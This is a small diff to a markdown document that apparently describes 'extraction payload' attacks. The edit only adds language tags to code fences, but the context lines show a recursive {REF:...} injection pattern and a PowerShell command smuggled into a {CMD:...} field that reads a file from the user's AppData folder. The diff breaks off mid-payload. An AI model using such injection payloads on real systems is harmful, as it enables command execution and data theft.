@@ -76,7 +76,7 @@ deterministically.
 
 Reference pattern:
 
-```
+```text
 Entry 1: {REF:I@I:0}
 Entry 2: {REF:I@I:0 -{REF:I@I:0}}
 Entry 3: {REF:I@I:0 -{REF:I@I:0} -{REF:I@I:0 -{REF:I@I:0}}}
@@ -113,7 +113,7 @@ def generate_extraction_payload(seeds=["0", "1", "2"], max_depth=20):
 
 ## Variant 4: Periodic Loop via {CMD} for Unlimited Extraction
 
-```
+```bash
 {REF:I@I:0 {CMD:/PowerShell.exe -C "
   $eus='';
   foreach($line in gc $env:APPDATA'\extract.csv') {
